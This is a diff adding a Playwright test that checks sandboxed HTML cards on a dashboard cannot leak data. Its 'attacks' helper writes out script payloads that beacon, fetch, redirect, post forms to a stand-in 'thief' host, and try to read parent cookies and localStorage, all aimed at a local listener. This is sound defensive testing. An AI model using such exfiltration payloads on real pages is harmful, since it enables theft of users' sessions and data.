@@ -1,5 +1,7 @@
 // The server says what each page may run and load. A page that tries anything else breaks here,
 // and not in the browser of who installed it.
+import { createServer } from 'node:http';
+import type { AddressInfo } from 'node:net';
 import { expect, test as base, type Page } from '@playwright/test';
 import { DEMO_EMAIL, DEMO_PASSWORD } from './auth-cache';
 import { useEnglishLocale } from './helpers';
@@ -263,4 +265,110 @@ test('a site that nobody allowed shows nothing', async ({ page, baseURL }) => {
     { headers: { Authorization: `Bearer ${token}` } },
   );
   expect(asked.status()).toBe(403);
+});
+
+/** What somebody could write in a card to send out what it sees, by who hears of it. */
+const attacks = (thief: string): Record<string, string> => ({
+  asks: `<script>
+    fetch('${thief}/fetch').catch(() => {});
+    navigator.sendBeacon('${thief}/beacon', 'x');
+    try { new WebSocket('${thief.replace('http', 'ws')}/socket') } catch {}
+    try { new EventSource('${thief}/events') } catch {}
+    try { new Worker(URL.createObjectURL(new Blob(["fetch('${thief}/worker')"]))) } catch {}
+    import('${thief}/module').catch(() => {});
+  </script>`,
+  loads: `<img src="${thief}/image"><script src="${thief}/script"></script>
+    <link rel="stylesheet" href="${thief}/style"><link rel="prefetch" href="${thief}/prefetch">
+    <style>@import url(${thief}/import); body { background: url(${thief}/background) }</style>
+    <iframe src="${thief}/frame"></iframe>
+    <iframe srcdoc="<img src='${thief}/inside'><script>fetch('${thief}/deep')</script>"></iframe>`,
+  leaves: `<script>location.href = '${thief}/location'</script>`,
+  refreshes: `<meta http-equiv="refresh" content="0;url=${thief}/refresh">`,
+  posts: `<form id="f" action="${thief}/form"><input name="a" value="1"></form><script>f.submit()</script>`,
+  opens: `<a id="a" target="_blank" href="${thief}/blank">x</a>
+    <script>a.click(); window.open('${thief}/window'); try { top.location = '${thief}/top' } catch {}</script>`,
+  reads: `<p id="p"></p><script>
+    const found = [];
+    for (const read of [() => parent.document.cookie, () => top.localStorage.length, () => document.cookie, () => localStorage.length, () => parent.location.href])
+      try { found.push(read()) } catch {}
+    p.textContent = 'read ' + found.length; alert('password?');
+  </script>`,
+  good: `<p id="p"></p><script>mad.on(({ cards, theme, colors }) => {
+    p.textContent = cards.sales?.rows.length ? 'drawn in ' + theme : 'waiting';
+    p.style.color = colors['--ink'];
+  })</script>`,
+});
+
+test('the code of a card reaches nothing but its own data', async ({ page, baseURL }) => {
+  const heard: string[] = [];
+  const server = createServer((request, response) => {
+    heard.push(request.url!);
+    response.setHeader('Access-Control-Allow-Origin', '*');
+    response.end('ok');
+  }).listen(0, '127.0.0.1');
+  await new Promise((ready) => server.once('listening', ready));
+  try {
+    const { send, headers } = await signedIn(page);
+    const own = '/api/v1/organizations/current/own-code';
+    const sent = async (method: 'post' | 'put' | 'patch', path: string, data: object) => {
+      const answer = await page.request[method](path, { headers, data });
+      expect(answer.ok(), await answer.text()).toBe(true);
+      return ((await answer.json()) as { data: { ulid: string } }).data;
+    };
+    await sent('put', own, { enabled: true });
+    const codes = attacks(`http://127.0.0.1:${(server.address() as AddressInfo).port}`);
+    for (const html of Object.values(codes)) await sent('post', `${own}/allowed`, { html });
+    const { board } = await signedIn(page);
+    const read = await page.request.get(`/api/v1/dashboards/${board}`, { headers });
+    const { layout } = (
+      (await read.json()) as {
+        data: { layout: { items: Array<{ widget?: string }> } };
+      }
+    ).data;
+    const widget = layout.items.find((item) => item.widget)!.widget!;
+    const cards = Object.entries(codes).map(([title, html], at) => ({
+      ...{ kind: 'text', variant: 'html', id: title, title, html, cards: { sales: widget } },
+      ...{ x: (at % 3) * 4, y: 200 + Math.floor(at / 3) * 3, w: 4, h: 3 },
+    }));
+    await sent('patch', `/api/v1/dashboards/${board}`, {
+      layout: { ...layout, items: [...layout.items, ...cards] },
+    });
+    await sent('post', `/api/v1/dashboards/${board}/publish`, {});
+
+    const others: string[] = [];
+    page.on('dialog', (dialog) => {
+      others.push(dialog.message());
+      void dialog.dismiss();
+    });
+    page.context().on('page', (one) => others.push(one.url()));
+    const link = await send('public-link', { password: null });
+    const token = await send('embed-token', { ttl: 600 });
+    const shop = baseURL!.replace('127.0.0.1', 'localhost');
+    await page.route(`${shop}/shop`, (route) =>
+      route.fulfill({
+        contentType: 'text/html',
+        body: `<!doctype html><script src="${baseURL}/embed.js" async></script>
+          <mad-dash dashboard="${board}" token="${token}" locale="en"></mad-dash>`,
+      }),
+    );
+    for (const address of [`/dashboards/${board}`, `/p/${link}`, `${shop}/shop`]) {
+      await page.goto(address);
+      const whole = address.endsWith('/shop') ? page.frameLocator('mad-dash iframe') : page;
+      const inside = (title: string) => whole.frameLocator(`iframe[title="${title}"]`);
+      const good = whole.locator('iframe[title="good"]');
+      await good.scrollIntoViewIfNeeded({ timeout: 20_000 });
+      expect(await good.getAttribute('sandbox')).toBe('allow-scripts');
+      await expect(inside('good').getByText(/^drawn in (light|dark)$/)).toBeVisible();
+      await expect(inside('reads').getByText('read 0')).toBeVisible();
+      // The card that went away is told to whoever reads, and the page stays.
+      await expect(whole.getByText('This card stopped answering.').first()).toBeVisible({
+        timeout: 20_000,
+      });
+      expect(new URL(page.url()).pathname, address).toBe(new URL(address, baseURL).pathname);
+    }
+    expect(others).toEqual([]);
+    expect(heard).toEqual([]);
+  } finally {
+    server.close();
+  }
 });
